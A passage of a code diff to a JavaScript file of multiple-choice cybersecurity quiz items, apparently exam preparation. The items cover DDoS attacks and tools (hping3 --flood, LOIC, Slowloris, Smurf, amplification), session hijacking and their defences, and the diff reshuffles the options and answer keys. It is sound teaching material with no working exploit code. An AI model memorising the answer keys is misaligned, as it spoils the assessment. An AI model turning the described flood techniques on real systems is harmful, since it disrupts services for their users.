+     "origin": "description",
+     "note": "Cloud WAFs and DDoS Scrubbing Centers absorb and filter volumetric and application layer DDoS attacks before traffic reaches origin servers.",
+     "id_options": [
       "Packets per Second (Mpps)",
       "Web Application Firewall (WAF) & Scrubbing Center",
       "Slowloris Attack",
       "Smurf attack"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Cloud WAFs and DDoS Scrubbing Centers absorb and filter volumetric and application layer DDoS attacks before traffic reaches origin servers."
+     ]
     },
     {
      "number": 114,
@@ -11599,14 +12851,20 @@ window.DESCRIPTION_SOURCE = {
       "What parameter in hping3 enables high-speed packet generation without waiting for incoming response ICMP/TCP packets?"
      ],
      "options": [
+      "--fast",
+      "--faster",
+      "--rand-source",
+      "--flood"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "The --flood flag instructs hping3 to send packets as fast as possible without displaying incoming reply packets.",
+     "id_options": [
       "High Orbit Ion Cannon (HOIC)",
       "State-Exhaustion Attack",
       "--flood",
       "Peer-to-peer attack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The --flood flag instructs hping3 to send packets as fast as possible without displaying incoming reply packets."
+     ]
     },
     {
      "number": 115,
@@ -11615,14 +12873,20 @@ window.DESCRIPTION_SOURCE = {
       "What DoS attack vector floods open UDP ports across a subnet, generating ICMP Destination Unreachable replies that consume bandwidth?"
      ],
      "options": [
+      "HTTP Flood",
+      "ICMP Flood",
+      "UDP Flood",
+      "SYN Flood"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "UDP Flooding sends high volumes of UDP packets to random target ports, forcing the system to check services and issue ICMP unreachable messages.",
+     "id_options": [
       "UDP Flood",
       "Rate Limiting / Traffic Policing",
       "Land Attack",
       "SYN flood attack"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "UDP Flooding sends high volumes of UDP packets to random target ports, forcing the system to check services and issue ICMP unreachable messages."
+     ]
     },
     {
      "number": 116,
@@ -11631,14 +12895,20 @@ window.DESCRIPTION_SOURCE = {
       "Which metric measures the volume of a DDoS attack in terms of data transfer rate across network transit links?"
      ],
      "options": [
+      "Packets per Second (Mpps)",
+      "Bits per Second (Gbps / Tbps)",
+      "Requests per Second (RPS)",
+      "Connections per Second (CPS)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Volumetric DDoS attacks are measured in Gigabits per second (Gbps) or Terabits per second (Tbps).",
+     "id_options": [
       "Application Layer (Layer 7) DDoS",
       "DRDoS attack",
       "Bits per Second (Gbps / Tbps)",
       "State-Exhaustion Attack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Volumetric DDoS attacks are measured in Gigabits per second (Gbps) or Terabits per second (Tbps)."
+     ]
     },
     {
      "number": 117,
@@ -11648,13 +12918,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "Packets per Second (Mpps)",
-      "Application Layer (Layer 7) DDoS",
-      "Ping of death attack",
-      "LOIC"
+      "Bits per Second (Gbps)",
+      "Requests per Second (RPS)",
+      "Transactions per Day"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "Protocol DDoS attacks targeting routers and firewalls are measured in Millions of Packets per Second (Mpps)."
+     "note": "Protocol DDoS attacks targeting routers and firewalls are measured in Millions of Packets per Second (Mpps).",
+     "id_options": [
+      "Packets per Second (Mpps)",
+      "Application Layer (Layer 7) DDoS",
+      "Ping of death attack",
+      "LOIC"
+     ]
     },
     {
      "number": 118,
@@ -11663,14 +12939,20 @@ window.DESCRIPTION_SOURCE = {
       "What technique relies on distributing a network of software agents (zombies) controlled by a central Command-and-Control (C2) server?"
      ],
      "options": [
+      "Honeypot Infrastructure",
+      "Load Balancer Cluster",
+      "Botnet Infrastructure",
+      "Content Delivery Network"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Botnets consist of thousands of infected zombie hosts connected to a C2 infrastructure to perform coordinated attacks.",
+     "id_options": [
       "Ping of Death",
       "TCP SYN Flood Attack",
       "Land Attack",
       "Botnet Infrastructure"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Botnets consist of thousands of infected zombie hosts connected to a C2 infrastructure to perform coordinated attacks."
+     ]
     },
     {
      "number": 119,
@@ -11679,14 +12961,20 @@ window.DESCRIPTION_SOURCE = {
       "Which HTTP slow-rate DoS tool sends legitimate-looking HTTP POST requests with a large Content-Length header value while transmitting body bytes extremely slowly?"
      ],
      "options": [
+      "Smurf",
+      "LOIC",
+      "R-U-Dead-Yet (RUDY)",
+      "Slowloris"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "R-U-Dead-Yet (RUDY) targets web applications by submitting long POST requests and sending body fields 1 byte at a time.",
+     "id_options": [
       "Phlashing",
       "R-U-Dead-Yet (RUDY)",
       "Botnet Infrastructure",
       "State-Exhaustion Attack"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "R-U-Dead-Yet (RUDY) targets web applications by submitting long POST requests and sending body fields 1 byte at a time."
+     ]
     },
     {
      "number": 120,
@@ -11695,14 +12983,20 @@ window.DESCRIPTION_SOURCE = {
       "What network security control limits the rate of incoming ICMP or SYN packets permitted per second on a firewall or router interface?"
      ],
      "options": [
+      "Network Address Translation",
+      "Port Mirroring",
+      "Rate Limiting / Traffic Policing",
+      "Load Balancing"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Rate limiting restricts the maximum number of packets per second allowed through a network interface to prevent resource exhaustion.",
+     "id_options": [
       "Rate Limiting / Traffic Policing",
       "NetBIOS Enumerator",
       "Smurf Attack",
       "ICMP flood"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Rate limiting restricts the maximum number of packets per second allowed through a network interface to prevent resource exhaustion."
+     ]
     },
     {
      "number": 121,
@@ -11711,14 +13005,20 @@ window.DESCRIPTION_SOURCE = {
       "What protocol defense on edge routers drops incoming IP packets whose source IP addresses do not match the valid subnet routing table (mitigating IP spoofing)?"
      ],
      "options": [
+      "Dynamic ARP Inspection (DAI)",
+      "Unicast Reverse Path Forwarding (uRPF)",
+      "Port Security",
+      "Network Address Translation (NAT)"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Unicast Reverse Path Forwarding (uRPF) verifies that packet source IP addresses match reachable interface routing table entries.",
+     "id_options": [
       "SYN Cookies",
       "Unicast Reverse Path Forwarding (uRPF)",
       "Packets per Second (Mpps)",
       "Application Layer (Layer 7) DDoS"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Unicast Reverse Path Forwarding (uRPF) verifies that packet source IP addresses match reachable interface routing table entries."
+     ]
     },
     {
      "number": 122,
@@ -11727,14 +13027,20 @@ window.DESCRIPTION_SOURCE = {
       "What type of DoS attack targets stateful firewalls and load balancers by filling up their active TCP connection tracking tables?"
      ],
      "options": [
+      "Volumetric Flood Attack",
+      "Amplification Attack",
+      "State-Exhaustion Attack",
+      "Buffer Overflow Attack"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "State-Exhaustion attacks target firewalls and load balancers, consuming connection state tables.",
+     "id_options": [
       "Slowloris Attack",
       "State-Exhaustion Attack",
       "Low Orbit Ion Cannon (LOIC)",
       "Web Application Firewall (WAF) & Scrubbing Center"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "State-Exhaustion attacks target firewalls and load balancers, consuming connection state tables."
+     ]
     },
     {
      "number": 123,
@@ -11743,14 +13049,20 @@ window.DESCRIPTION_SOURCE = {
       "Which open-source DDoS tool features a simple GUI allowing non-technical users to flood target IP addresses with TCP, UDP, or HTTP requests?"
      ],
      "options": [
+      "HOIC (High Orbit Ion Cannon)",
+      "LOIC (Low Orbit Ion Cannon)",
+      "Hping3",
+      "Slowloris"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "LOIC is an easy-to-use GUI tool popular among script kiddies for executing basic TCP/UDP/HTTP packet floods.",
+     "id_options": [
       "SYN flood",
       "DRDoS attack",
       "LOIC (Low Orbit Ion Cannon)",
       "Permanent Denial-of-Service attack"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "LOIC is an easy-to-use GUI tool popular among script kiddies for executing basic TCP/UDP/HTTP packet floods."
+     ]
     },
     {
      "number": 124,
@@ -11759,14 +13071,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the primary operational objective of a Denial-of-Service (DoS) attack?"
      ],
      "options": [
+      "To steal confidential data from the targeted system without being noticed",
+      "To gain administrator privileges on the targeted system",
+      "To degrade or completely disrupt the availability of a targeted service or system for legitimate users",
+      "To alter records in the targeted database"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The sole objective of a DoS attack is to compromise Availability within the CIA triad.",
+     "id_options": [
       "Regenerating and issuing a completely new session token immediately after a user successfully logs in.",
       "To degrade or completely disrupt the availability of a targeted service or system for legitimate users",
       "A hacker prevents a legitimate user (or group of users) from accessing a service",
       "Make a system or service unavailable to legitimate users"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "The sole objective of a DoS attack is to compromise Availability within the CIA triad."
+     ]
     },
     {
      "number": 125,
@@ -11775,14 +13093,20 @@ window.DESCRIPTION_SOURCE = {
       "How does a denial-of-service attack work?"
      ],
      "options": [
-      "Make a system or service unavailable to legitimate users",
-      "To degrade or completely disrupt the availability of a targeted service or system for legitimate users",
-      "To bypass authentication by taking over an established, valid user session token",
+      "A hacker takes over a user's session and reads their confidential data",
+      "A hacker tries to decipher a password by using a system that subsequently crashes the network",
+      "A hacker uses every character, word, or letter to guess a password",
       "A hacker prevents a legitimate user (or group of users) from accessing a service"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "A denial-of-service attack floods or crashes a target so legitimate users cannot use the service."
+     "note": "A denial-of-service attack floods or crashes a target so legitimate users cannot use the service.",
+     "id_options": [
+      "Make a system or service unavailable to legitimate users",
+      "To degrade or completely disrupt the availability of a targeted service or system for legitimate users",
+      "To bypass authentication by taking over an established, valid user session token",
+      "A hacker prevents a legitimate user (or group of users) from accessing a service"
+     ]
     },
     {
      "number": 126,
@@ -11791,14 +13115,20 @@ window.DESCRIPTION_SOURCE = {
       "What classic transport-layer Denial of Service attack exploits the TCP three-way handshake by transmitting thousands of SYN packets with spoofed source IPs?"
      ],
      "options": [
+      "UDP Flood Attack",
+      "TCP SYN Flood Attack",
+      "Ping of Death Attack",
+      "Teardrop Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "When a server receives a SYN packet, it allocates memory in its SYN backlog queue and transmits a SYN-ACK. If the client never replies with an ACK, the connection remains in a SYN_RECEIVED half-open state until timeout. A high-volume flood fills the backlog queue, denying service to legitimate clients.",
+     "id_options": [
       "TCP SYN Flood Attack",
       "Fragmentation attack",
       "Smurf Attack",
       "Rate Limiting / Traffic Policing"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "When a server receives a SYN packet, it allocates memory in its SYN backlog queue and transmits a SYN-ACK. If the client never replies with an ACK, the connection remains in a SYN_RECEIVED half-open state until timeout. A high-volume flood fills the backlog queue, denying service to legitimate clients."
+     ]
     },
     {
      "number": 127,
@@ -11807,14 +13137,20 @@ window.DESCRIPTION_SOURCE = {
       "What kernel-level mitigation defeats TCP SYN flood attacks by encoding connection parameters into the Initial Sequence Number (ISN)?"
      ],
      "options": [
+      "TCP Window Scaling",
+      "Nagle's Algorithm",
+      "SYN Cookies",
+      "ICMP Rate Limiting"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "When SYN Cookies are enabled on Linux/Windows servers, the server does not allocate memory for half-open connections. Instead, it crafts a cryptographically hashed sequence number sent back in the SYN-ACK. Memory is allocated only if the client completes the handshake with a valid ACK containing that cookie.",
+     "id_options": [
       "State-Exhaustion Attack",
       "DDoS attacks originate from multiple distributed systems",
       "SYN Cookies",
       "SYN flood"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "When SYN Cookies are enabled on Linux/Windows servers, the server does not allocate memory for half-open connections. Instead, it crafts a cryptographically hashed sequence number sent back in the SYN-ACK. Memory is allocated only if the client completes the handshake with a valid ACK containing that cookie."
+     ]
     },
     {
      "number": 128,
@@ -11823,14 +13159,20 @@ window.DESCRIPTION_SOURCE = {
       "What application-layer DoS attack holds web server worker threads open by transmitting partial HTTP headers at extremely slow intervals without completing the request?"
      ],
      "options": [
+      "HTTP GET Flood Attack",
+      "Slowloris Attack",
+      "Smurf Attack",
+      "Teardrop Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Slowloris opens hundreds of HTTP connections to a target web server (e.g., Apache) and periodically sends incomplete headers (such as X-a: b\\r\\n) every few seconds. Because the request never completes, the server keeps worker threads open indefinitely until its connection pool (MaxRequestWorkers) is completely exhausted.",
+     "id_options": [
       "Bits per Second (Gbps / Tbps)",
       "Phlashing",
       "Octoparse",
       "Slowloris Attack"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Slowloris opens hundreds of HTTP connections to a target web server (e.g., Apache) and periodically sends incomplete headers (such as X-a: b\\r\\n) every few seconds. Because the request never completes, the server keeps worker threads open indefinitely until its connection pool (MaxRequestWorkers) is completely exhausted."
+     ]
     },
     {
      "number": 129,
@@ -11839,14 +13181,20 @@ window.DESCRIPTION_SOURCE = {
       "What DDoS attack technique spoofs the victim's IP address and sends small queries to misconfigured UDP services to bounce massive response payloads onto the victim?"
      ],
      "options": [
+      "Session Splicing Attack",
+      "Amplification and Reflection Attack",
+      "Peer-to-Peer Attack",
+      "Permanent Denial of Service Attack"
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Because UDP is connectionless and unauthenticated, source IPs can be spoofed. In an NTP amplification attack, a 234-byte monlist query returns up to 100 packets totaling thousands of bytes. Reflecting this traffic off thousands of open servers amplifies the attack volume by up to 500x onto the victim's pipe.",
+     "id_options": [
       "Fragmentation attack",
       "Slowloris Attack",
       "UDP flood",
       "Amplification and Reflection Attack"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Because UDP is connectionless and unauthenticated, source IPs can be spoofed. In an NTP amplification attack, a 234-byte monlist query returns up to 100 packets totaling thousands of bytes. Reflecting this traffic off thousands of open servers amplifies the attack volume by up to 500x onto the victim's pipe."
+     ]
     },
     {
      "number": 130,
@@ -11855,14 +13203,20 @@ window.DESCRIPTION_SOURCE = {
       "What legacy ICMP denial of service attack transmits ICMP Echo Requests with the victim's spoofed source IP to a network's broadcast address?"
      ],
      "options": [
+      "Land Attack",
+      "Ping of Death Attack",
+      "Fraggle Attack",
+      "Smurf Attack"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "In a Smurf attack, an attacker sends ICMP pings to an intermediary broadcast address (e.g., 192.168.1.255) with the source IP spoofed as the victim. Every live machine on that subnet transmits an ICMP Echo Reply back to the victim. (A similar attack using UDP echo packets is called a Fraggle attack).",
+     "id_options": [
       "Packet sniffing",
       "Smurf Attack",
       "Bits per Second (Gbps / Tbps)",
       "Land Attack"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "In a Smurf attack, an attacker sends ICMP pings to an intermediary broadcast address (e.g., 192.168.1.255) with the source IP spoofed as the victim. Every live machine on that subnet transmits an ICMP Echo Reply back to the victim. (A similar attack using UDP echo packets is called a Fraggle attack)."
+     ]
     },
     {
      "number": 131,
@@ -12562,14 +13916,20 @@ window.DESCRIPTION_SOURCE = {
       "Which network-level session hijacking technique requires an attacker to predict the 32-bit TCP Sequence Number (ISN) generated by a target host during connection establishment?"
      ],
      "options": [
+      "Application-Level Cookie Replay",
+      "Session Fixation",
+      "UDP Session Hijacking",
+      "Blind TCP Session Hijacking"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Blind TCP Session Hijacking involves predicting TCP initial sequence numbers (ISNs) to inject malicious TCP packets without seeing responses.",
+     "id_options": [
       "DoS attack",
       "Monitor",
       "Blind TCP Session Hijacking",
       "Session Timeout Limits"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Blind TCP Session Hijacking involves predicting TCP initial sequence numbers (ISNs) to inject malicious TCP packets without seeing responses."
+     ]
     },
     {
      "number": 178,
@@ -12578,14 +13938,20 @@ window.DESCRIPTION_SOURCE = {
       "What HTTP response security header prevents SSL Stripping attacks by instructing browsers to exclusively interact with a domain over HTTPS for a specified duration?"
      ],
      "options": [
+      "CSP (Content Security Policy)",
+      "X-Frame-Options",
+      "CORS (Cross-Origin Resource Sharing)",
+      "HSTS (HTTP Strict Transport Security)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "HSTS (Strict-Transport-Security: max-age=31536000) forces web browsers to communicate strictly over encrypted HTTPS.",
+     "id_options": [
       "Blind TCP Session Hijacking",
       "Blind hijacking",
       "HSTS (HTTP Strict Transport Security)",
       "Session desynchronization"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "HSTS (Strict-Transport-Security: max-age=31536000) forces web browsers to communicate strictly over encrypted HTTPS."
+     ]
     },
     {
      "number": 179,
@@ -12594,14 +13960,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive control ensures that web application session tokens are destroyed on both client and server side when a user clicks 'Log Out'?"
      ],
      "options": [
+      "Session Invalidation / Server-Side Session Termination",
+      "Password Complexity Enforcement",
+      "Client-Side Cookie Hiding",
+      "Account Lockout Policy"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Proper session management requires immediate server-side session destruction (session_destroy()) upon logout.",
+     "id_options": [
       "HSTS (HTTP Strict Transport Security)",
       "IP spoofing",
       "tcpkill",
       "Session Invalidation / Server-Side Session Termination"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Proper session management requires immediate server-side session destruction (session_destroy()) upon logout."
+     ]
     },
     {
      "number": 180,
@@ -12610,14 +13982,20 @@ window.DESCRIPTION_SOURCE = {
       "Which network tool allows an attacker to reset active TCP connections across a local subnet by sniffing TCP packets and injecting spoofed TCP RST packets?"
      ],
      "options": [
-      "Cryptographic Pseudo-Random Number Generator (CSPRNG)",
-      "Session ID prediction",
-      "DoS attack",
+      "netstat",
+      "tcpdump",
+      "traceroute",
       "tcpkill"
      ],
      "correct_index": 3,
      "origin": "description",
-     "note": "tcpkill (part of dsniff) sniffs active TCP connections and sends spoofed TCP RST packets to abruptly terminate sessions."
+     "note": "tcpkill (part of dsniff) sniffs active TCP connections and sends spoofed TCP RST packets to abruptly terminate sessions.",
+     "id_options": [
+      "Cryptographic Pseudo-Random Number Generator (CSPRNG)",
+      "Session ID prediction",
+      "DoS attack",
+      "tcpkill"
+     ]
     },
     {
      "number": 181,
@@ -12626,14 +14004,20 @@ window.DESCRIPTION_SOURCE = {
       "What Cookie attribute prevents session cookies from being transmitted in cross-site requests (e.g., image tags or cross-domain POST forms), mitigating CSRF and session leaks?"
      ],
      "options": [
+      "Max-Age=0",
+      "HttpOnly",
+      "SameSite=Strict",
+      "Secure"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The SameSite=Strict attribute prevents browsers from sending cookies along with cross-site requests.",
+     "id_options": [
       "DoS attack",
       "ACK Storm",
       "SameSite=Strict",
       "Monitoring"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The SameSite=Strict attribute prevents browsers from sending cookies along with cross-site requests."
+     ]
     },
     {
      "number": 182,
@@ -12642,14 +14026,20 @@ window.DESCRIPTION_SOURCE = {
       "Which browser extension allows security testers to view, edit, and manipulate active HTTP session cookies directly inside Firefox or Chrome?"
      ],
      "options": [
+      "Wappalyzer",
+      "uBlock Origin",
+      "FoxyProxy",
+      "Cookie Editor / EditThisCookie"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Cookie Editor extensions allow manual viewing, modifying, and importing/exporting of session cookies for testing.",
+     "id_options": [
       "Session identifier exposure",
       "Cookie Editor / EditThisCookie",
       "Session ID prediction",
       "IP spoofing"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Cookie Editor extensions allow manual viewing, modifying, and importing/exporting of session cookies for testing."
+     ]
     },
     {
      "number": 183,
@@ -12659,13 +14049,19 @@ window.DESCRIPTION_SOURCE = {
      ],
      "options": [
       "ACK Storm",
-      "Weak session ID generation",
-      "OWASP ZAP",
-      "Session ID prediction"
+      "Smurf Storm",
+      "RST Injection",
+      "SYN Flood"
      ],
      "correct_index": 0,
      "origin": "description",
-     "note": "An ACK Storm occurs when desynchronized Sequence/ACK numbers cause client and server to repeatedly send TCP ACK packets back and forth."
+     "note": "An ACK Storm occurs when desynchronized Sequence/ACK numbers cause client and server to repeatedly send TCP ACK packets back and forth.",
+     "id_options": [
+      "ACK Storm",
+      "Weak session ID generation",
+      "OWASP ZAP",
+      "Session ID prediction"
+     ]
     },
     {
      "number": 184,
@@ -12674,14 +14070,20 @@ window.DESCRIPTION_SOURCE = {
       "What defensive developer practice mitigates Session Fixation vulnerabilities?"
      ],
      "options": [
+      "Regenerating a brand-new session ID immediately upon user authentication",
+      "Placing the session ID in the URL so it can be audited",
+      "Keeping the same session ID before and after the user logs in",
+      "Increasing the idle timeout of authenticated sessions"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Web applications must invalidate pre-login session IDs and issue new session tokens immediately after successful authentication.",
+     "id_options": [
       "Absence of account lockout for invalid session IDs",
       "4 -> 2 -> 1 -> 3 -> 5",
       "Regenerating a brand-new session ID immediately upon user authentication",
       "Taking control of an existing authenticated communication session"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Web applications must invalidate pre-login session IDs and issue new session tokens immediately after successful authentication."
+     ]
     },
     {
      "number": 185,
@@ -12690,14 +14092,20 @@ window.DESCRIPTION_SOURCE = {
       "What security practice limits the duration an idle user session remains active before automatically logging out and destroying the session token?"
      ],
      "options": [
+      "Session Timeout Limits",
+      "Account Lockout Threshold",
+      "Password Expiry Policy",
+      "Persistent Session Cookies"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Enforcing idle session timeouts (e.g., 15 minutes) minimizes the time window available for session hijacking.",
+     "id_options": [
       "Session Invalidation / Server-Side Session Termination",
       "Session Timeout Limits",
       "Cookie Editor / EditThisCookie",
       "SameSite=Strict"
-     ],
-     "correct_index": 1,
-     "origin": "description",
-     "note": "Enforcing idle session timeouts (e.g., 15 minutes) minimizes the time window available for session hijacking."
+     ]
     },
     {
      "number": 186,
@@ -12706,14 +14114,20 @@ window.DESCRIPTION_SOURCE = {
       "Why is passing session identifiers via URL query parameters (http://example.com/app?sessionid=XYZ) considered extremely insecure?"
      ],
      "options": [
+      "URL parameters are deleted before the server can validate them",
+      "Browsers cannot send URL parameters over HTTPS",
+      "URL parameters are always encrypted twice and slow down the server",
+      "URL parameters are stored in cleartext server access logs, browser history, and HTTP Referer headers"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Session IDs in URLs are exposed in server logs, browser history, proxy logs, and Referer headers sent to third-party sites.",
+     "id_options": [
       "URL parameters are stored in cleartext server access logs, browser history, and HTTP Referer headers",
       "Regenerating a brand-new session ID immediately upon user authentication",
       "Absence of account lockout for invalid session IDs",
       "Regenerating and issuing a completely new session token immediately after a user successfully logs in."
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Session IDs in URLs are exposed in server logs, browser history, proxy logs, and Referer headers sent to third-party sites."
+     ]
     },
     {
      "number": 187,
@@ -12722,14 +14136,20 @@ window.DESCRIPTION_SOURCE = {
       "What cryptographic technology protects application layer session data from network-level session hijacking and ARP sniffing?"
      ],
      "options": [
+      "Network Address Translation",
+      "Base64 Encoding",
+      "TLS / HTTPS Encryption",
+      "MD5 Hashing"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "TLS/HTTPS encrypts all application layer HTTP traffic, preventing network sniffers from viewing session cookies or payloads.",
+     "id_options": [
       "UDP flood attack",
       "Session desynchronization",
       "Session Fixation",
       "TLS / HTTPS Encryption"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "TLS/HTTPS encrypts all application layer HTTP traffic, preventing network sniffers from viewing session cookies or payloads."
+     ]
     },
     {
      "number": 188,
@@ -12738,14 +14158,20 @@ window.DESCRIPTION_SOURCE = {
       "What parameter in ASP.NET or PHP session configurations generates cryptographically secure, unpredictable, high-entropy session IDs?"
      ],
      "options": [
+      "Sequential Counter Generator",
+      "Timestamp-Based Identifier",
+      "MD5 of the Username",
+      "Cryptographic Pseudo-Random Number Generator (CSPRNG)"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "Session IDs must be generated using a CSPRNG to prevent attackers from predicting valid session tokens.",
+     "id_options": [
       "Indefinite session timeout",
       "Weak session ID generation",
       "Cryptographic Pseudo-Random Number Generator (CSPRNG)",
       "Session Fixation"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "Session IDs must be generated using a CSPRNG to prevent attackers from predicting valid session tokens."
+     ]
     },
     {
      "number": 189,
@@ -12754,14 +14180,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the primary technical objective of session hijacking?"
      ],
      "options": [
+      "To bypass authentication by taking over an established, valid user session token",
+      "To scan a network for open ports",
+      "To crack the password hashes stored in the database",
+      "To make a web server unavailable to every user"
+     ],
+     "correct_index": 0,
+     "origin": "description",
+     "note": "Session hijacking aims to gain unauthorized access to a user's authenticated account without knowing their password.",
+     "id_options": [
       "Regenerating and issuing a completely new session token immediately after a user successfully logs in.",
       "4 -> 2 -> 1 -> 3 -> 5",
       "Regenerating a brand-new session ID immediately upon user authentication",
       "To bypass authentication by taking over an established, valid user session token"
-     ],
-     "correct_index": 3,
-     "origin": "description",
-     "note": "Session hijacking aims to gain unauthorized access to a user's authenticated account without knowing their password."
+     ]
     },
     {
      "number": 190,
@@ -12770,14 +14202,20 @@ window.DESCRIPTION_SOURCE = {
       "What session hijacking attack occurs when an attacker forces a victim to use a known session identifier chosen by the attacker, allowing the attacker to hijack the session once the victim authenticates?"
      ],
      "options": [
+      "Cross-Site Request Forgery",
+      "Session Replay",
+      "Session Sidejacking",
+      "Session Fixation"
+     ],
+     "correct_index": 3,
+     "origin": "description",
+     "note": "In a Session Fixation attack, the application fails to issue a new session token upon authentication. The attacker sends the victim a link with a preset session token (e.g., login.php?SID=attacker_token). When the victim logs in, that token becomes authenticated, granting the attacker access.",
+     "id_options": [
       "Monitoring",
       "HSTS (HTTP Strict Transport Security)",
       "Session Fixation",
       "Session cookies"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "In a Session Fixation attack, the application fails to issue a new session token upon authentication. The attacker sends the victim a link with a preset session token (e.g., login.php?SID=attacker_token). When the victim logs in, that token becomes authenticated, granting the attacker access."
+     ]
     },
     {
      "number": 191,
@@ -12786,14 +14224,20 @@ window.DESCRIPTION_SOURCE = {
       "What is the primary remediation to completely eliminate Session Fixation vulnerabilities?"
      ],
      "options": [
+      "Increasing the length of the session timeout for authenticated users.",
+      "Regenerating and issuing a completely new session token immediately after a user successfully logs in.",
+      "Reusing the pre-login session token after the user authenticates.",
+      "Placing the session identifier in the URL instead of a cookie."
+     ],
+     "correct_index": 1,
+     "origin": "description",
+     "note": "Applications must invalidate existing pre-authentication session tokens upon successful authentication and issue a new, cryptographically random session ID. This ensures any session ID the attacker previously knew becomes obsolete immediately upon login.",
+     "id_options": [
       "Regenerating and issuing a completely new session token immediately after a user successfully logs in.",
       "To bypass authentication by taking over an established, valid user session token",
       "URL parameters are stored in cleartext server access logs, browser history, and HTTP Referer headers",
       "Regenerating a brand-new session ID immediately upon user authentication"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Applications must invalidate existing pre-authentication session tokens upon successful authentication and issue a new, cryptographically random session ID. This ensures any session ID the attacker previously knew becomes obsolete immediately upon login."
+     ]
     },
     {
      "number": 192,
@@ -12802,14 +14246,20 @@ window.DESCRIPTION_SOURCE = {
       "What tool inside the Burp Suite professional suite evaluates the cryptographic randomness and unpredictability (entropy) of session tokens generated by a web application?"
      ],
      "options": [
+      "Burp Intruder",
+      "Burp Repeater",
+      "Burp Sequencer",
+      "Burp Decoder"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "Burp Sequencer captures thousands of session tokens or CSRF tokens issued by an application and executes statistical tests (FIPS 140-2 randomness tests, Shannon entropy) to determine if tokens are predictable or follow sequential mathematical patterns that could be brute-forced.",
+     "id_options": [
       "Burp Sequencer",
       "Session desynchronization",
       "Command injection",
       "IP spoofing"
-     ],
-     "correct_index": 0,
-     "origin": "description",
-     "note": "Burp Sequencer captures thousands of session tokens or CSRF tokens issued by an application and executes statistical tests (FIPS 140-2 randomness tests, Shannon entropy) to determine if tokens are predictable or follow sequential mathematical patterns that could be brute-forced."
+     ]
     },
     {
      "number": 193,
@@ -13208,14 +14658,20 @@ window.DESCRIPTION_SOURCE = {
       "What HTTP header attribute instructs web browsers to prevent client-side JavaScript (e.g., document.cookie) from accessing session cookies, mitigating XSS-based cookie theft?"
      ],
      "options": [
+      "Domain",
+      "SameSite",
+      "HttpOnly",
+      "Secure"
+     ],
+     "correct_index": 2,
+     "origin": "description",
+     "note": "The HttpOnly flag prevents client-side scripts like JavaScript from reading cookie data via document.cookie.",
+     "id_options": [
       "SameSite",
       "Secure",
       "HttpOnly",
       "Intrusion prevention system"
-     ],
-     "correct_index": 2,
-     "origin": "description",
-     "note": "The HttpOnly flag prevents client-side scripts like JavaScript from reading cookie data via document.cookie."
+     ]
     },
     {
      "number": 220,
@@ -13224,14 +14680,20 @@ window.DESCRIPTION_SOURCE = {
       "What HTTP response header attribute ensures that session cookies are ONLY transmitted over encrypted HTTPS connections and dropped over plaintext HTTP?"
      ],
      "options": [
+      "HttpOnly",
+      "Path",
+      "SameSite",
+      "Secure"
+     ],
+     "correct_index": 3,
